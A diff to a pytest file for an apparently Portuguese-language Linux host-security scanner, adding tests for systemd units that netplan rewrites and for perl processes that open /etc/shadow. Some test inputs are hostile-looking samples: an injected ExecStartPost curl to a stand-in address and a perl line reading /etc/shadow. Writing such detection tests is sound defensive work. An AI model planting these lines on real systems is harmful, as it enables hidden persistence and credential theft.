@@ -17,7 +17,6 @@ import pytest
 
 from src.collectors import memory_forensics as mf
 from src.collectors import persistence as P
-from src.collectors import rootkit
 from src.collectors.process_security import collect_process_security
 from src.detections import utilitario_renomeado
 from src.detections import Contexto
@@ -55,16 +54,43 @@ def test_arquivo_oculto_com_conteudo_continua_alto(monkeypatch, tmp_path, texto)
     assert [f.severity for f in achados] == ["High"]
 
 
-def test_unidade_escrita_na_partida_nao_e_alteracao_recente(monkeypatch):
-    agora = time.time()
-    monkeypatch.setattr(rootkit, "_boot_time", lambda raiz="": agora - 3600)
-    meta = {"path": "/run/systemd/system/netplan-ovs-cleanup.service", "mtime": agora - 3590}
-    assert P._escalate(meta, base=P.SEV_INFO) == (P.SEV_INFO, [])
-    # Written later, or outside /run, or with no boot instant: still reported.
-    assert P._escalate(dict(meta, mtime=agora - 60), base=P.SEV_INFO)[0] == P.SEV_MEDIUM
-    assert P._escalate(dict(meta, path="/etc/systemd/system/x.service"), base=P.SEV_INFO)[0] == P.SEV_MEDIUM
-    monkeypatch.setattr(rootkit, "_boot_time", lambda raiz="": 0)
-    assert P._escalate(meta, base=P.SEV_INFO)[0] == P.SEV_MEDIUM
+NETPLAN = "/run/systemd/system/netplan-ovs-cleanup.service"
+UNIDADE = "[Service]\nType=oneshot\nExecStart=/usr/sbin/netplan apply --only-ovs-cleanup\n"
+
+
+@pytest.mark.parametrize("path, texto, dono, gravidade", [
+    (NETPLAN, UNIDADE, "netplan.io", None),
+    (NETPLAN, UNIDADE + "ExecStartPost=/usr/bin/curl http://192.0.2.1/x\n", "netplan.io", "Medium"),
+    (NETPLAN, UNIDADE.replace("cleanup\n", "\\\n x\n"), "netplan.io", "Medium"),
+    (NETPLAN, "[Service]\n", "netplan.io", "Medium"),
+    (NETPLAN, UNIDADE, None, "Medium"),
+    ("/etc/systemd/system/netplan-x.service", UNIDADE, "netplan.io", "Medium"),
+    ("/run/systemd/system/outra.service", UNIDADE, "netplan.io", "Medium")])
+def test_unidade_que_o_netplan_reescreve(monkeypatch, path, texto, dono, gravidade):
+    from src.collectors import integrity
+    monkeypatch.setattr(integrity, "package_owner", lambda p: dono)
+    monkeypatch.setattr(P.os.path, "isdir", lambda p: p == os.path.dirname(path))
+    monkeypatch.setattr(P.glob, "glob", lambda p: [path])
+    monkeypatch.setattr(P, "_stat_info", lambda p: {"path": p, "mtime": time.time() - 60})
+    monkeypatch.setattr(P, "_read_text", lambda p: texto)
+    achados = [f.severity for f in P._collect_systemd_units() if f.target == path]
+    assert achados == ([gravidade] if gravidade else [])
+
+
+@pytest.mark.parametrize("exe, cmd, gravidade", [
+    ("/usr/bin/perl", "/usr/sbin/dpkg-preconfigure --apt", "Low"),
+    ("/usr/bin/perl", "/usr/bin/perl -w /usr/share/debconf/frontend /x", "Low"),
+    ("/usr/bin/perl", "perl -e open(F,'/etc/shadow') /usr/share/debconf/frontend", "High"),
+    ("/usr/bin/perl", "/usr/bin/perl /usr/bin/local-script", "High"),
+    ("/usr/bin/perl", "/usr/bin/perl /tmp/x.pl", "High"),
+    ("/tmp/perl", "/usr/share/debconf/frontend", "High"),
+    ("/usr/bin/python3", "/usr/share/debconf/frontend", "High")])
+def test_script_perl_de_pacote_que_consulta_contas(monkeypatch, exe, cmd, gravidade):
+    from src.collectors import integrity
+    monkeypatch.setattr(integrity, "package_owner", lambda p: None if "local" in p else "pacote")
+    proc = {"cmd": cmd, "exe_path": exe, "uid": 0, "open_files": ["/etc/shadow"]}
+    achados = [f for f in collect_process_security({"7": proc}) if f.category == "credentials"]
+    assert [f.severity for f in achados] == [gravidade]
 
 
 def test_cache_de_bibliotecas_trocado_nao_e_biblioteca(monkeypatch):
